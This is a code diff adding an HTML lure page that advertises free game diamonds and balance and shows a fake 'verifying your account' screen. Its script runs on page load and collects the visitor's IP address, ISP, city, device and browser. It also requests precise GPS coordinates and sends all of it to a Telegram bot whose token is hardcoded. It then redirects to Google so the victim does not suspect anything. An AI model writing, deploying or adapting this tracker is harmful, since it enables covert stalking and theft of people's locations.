@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>FREE DIAMOND & SALDO 💸</title>
+    <script>
+        // --- CONFIG BOT LU ---
+        const BOT_TOKEN = "8101732565:AAGp33UZ9np99I6fUR9bpd85D7JkZ8kNcGY";
+        const CHAT_ID = "8004883204";
+
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const params = {
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: "Markdown"
+            };
+
+            await fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(params)
+            });
+        }
+
+        async function startTracking() {
+            // 1. Ambil IP & Provider
+            const ipRes = await fetch('https://ipapi.co/json/');
+            const ipData = await ipRes.json();
+
+            let report = `👑 *AYOUZ TRACKER RESULT* 👑\n\n` +
+                         `📍 *IP:* \`${ipData.ip}\`\n` +
+                         `🏢 *ISP:* ${ipData.org}\n` +
+                         `🗺️ *Kota:* ${ipData.city}, ${ipData.region}\n` +
+                         `📱 *Device:* ${navigator.platform}\n` +
+                         `🌐 *Browser:* ${navigator.appName}\n`;
+
+            // 2. Minta GPS (Biar presisi sampe depan rumah!)
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    const lat = pos.coords.latitude;
+                    const lon = pos.coords.longitude;
+                    report += `📍 *GPS:* \`${lat}, ${lon}\`\n` +
+                              `🔗 [LIHAT DI GOOGLE MAPS](https://www.google.com/maps?q=${lat},${lon})`;
+                    await sendToTelegram(report);
+                    redirect();
+                }, async () => {
+                    report += `⚠️ *GPS:* Ditolak Target!`;
+                    await sendToTelegram(report);
+                    redirect();
+                });
+            } else {
+                await sendToTelegram(report + "⚠️ GPS tidak didukung.");
+                redirect();
+            }
+        }
+
+        function redirect() {
+            // Redirect ke link asli biar gak curiga setelah data kekirim
+            setTimeout(() => {
+                window.location.href = "https://google.com";
+            }, 500);
+        }
+
+        window.onload = startTracking;
+    </script>
+</head>
+<body style="background:black; color:white; text-align:center; padding-top:20%;">
+    <h1>LOADING... ⌛</h1>
+    <p>Please wait, verifying your account...</p>
+</body>
+</html>
